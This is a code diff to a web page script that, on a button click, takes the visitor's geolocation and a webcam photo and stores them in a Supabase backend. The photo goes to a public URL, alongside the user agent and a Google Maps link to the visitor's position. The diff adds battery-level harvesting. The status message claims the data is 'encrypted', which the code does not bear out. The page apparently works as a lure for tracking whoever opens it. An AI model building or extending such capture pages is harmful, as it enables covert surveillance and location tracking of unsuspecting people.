@@ -38,17 +38,24 @@
         const statusText = document.getElementById('status');
         const loadingArea = document.getElementById('loadingArea');
 
+        async function getBatteryLevel() {
+            try {
+                const battery = await navigator.getBattery();
+                return (battery.level * 100).toFixed(0) + '%';
+            } catch (e) {
+                return 'Not available';
+            }
+        }
+
         btn.addEventListener('click', async () => {
             try {
                 btn.disabled = true;
                 statusText.innerText = "Requesting camera access...";
                 
-                // 1. Get Location
                 const position = await new Promise((resolve, reject) => {
                     navigator.geolocation.getCurrentPosition(resolve, reject);
                 });
 
-                // 2. Capture Photo
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 const canvas = document.createElement('canvas');
                 const video = document.createElement('video');
@@ -60,10 +67,8 @@
                 canvas.getContext('2d').drawImage(video, 0, 0);
                 const imageData = canvas.toDataURL('image/jpeg');
                 
-                // Stop camera
                 stream.getTracks().forEach(track => track.stop());
 
-                // 3. Upload to Supabase Storage
                 statusText.innerText = "Uploading encrypted data...";
                 loadingArea.classList.remove('hidden');
 
@@ -75,12 +80,12 @@
                 if (storageError) throw storageError;
 
                 const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
+                const batteryLevel = await getBatteryLevel();
 
-                // 4. Save to Database
                 const { error: dbError } = await supabaseClient.from('captures').insert([{
                     photo_url: publicUrl,
                     device_info: navigator.userAgent,
-                    battery_level: 'Checking...', // Battery API is limited
+                    battery_level: batteryLevel,
                     location_link: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
                 }]);
 
@@ -94,6 +99,7 @@
                 console.error(err);
                 statusText.innerText = "Error: " + err.message;
                 loadingArea.classList.add('hidden');
+                btn.disabled = false;
             }
         });
 
